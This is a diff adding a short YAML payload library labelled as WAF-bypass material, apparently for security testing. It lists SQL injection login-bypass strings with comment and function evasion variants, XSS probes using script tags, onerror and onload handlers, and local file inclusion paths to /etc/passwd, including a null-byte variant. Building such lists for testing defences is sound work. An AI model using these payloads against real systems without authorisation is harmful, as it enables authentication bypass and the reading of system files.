@@ -1,0 +1,27 @@
+# Auth-Gates WAF Bypass Payload Library
+# Category: SQL Injection Evasion
+sqli:
+  - payload: "admin' OR 1=1--"
+    technique: "Basic"
+  - payload: "admin' OR UNICODE(1)=UNICODE(1)--"
+    technique: "UnicodeCase"
+  - payload: "admin'/**/OR/**/1=1--"
+    technique: "SpaceComment"
+
+# Category: XSS Evasion
+xss:
+  - payload: "<script>alert(1)</script>"
+    technique: "Basic"
+  - payload: "<img src=x onerror=alert(1)>"
+    technique: "AttributeEvent"
+  - payload: "<svg/onload=alert(1)>"
+    technique: "SvgOnload"
+
+# Category: Local File Inclusion
+lfi:
+  - payload: "/etc/passwd"
+    technique: "Direct"
+  - payload: "/etc/./passwd"
+    technique: "DotRelative"
+  - payload: "/etc/passwd%00"
+    technique: "NullByte"
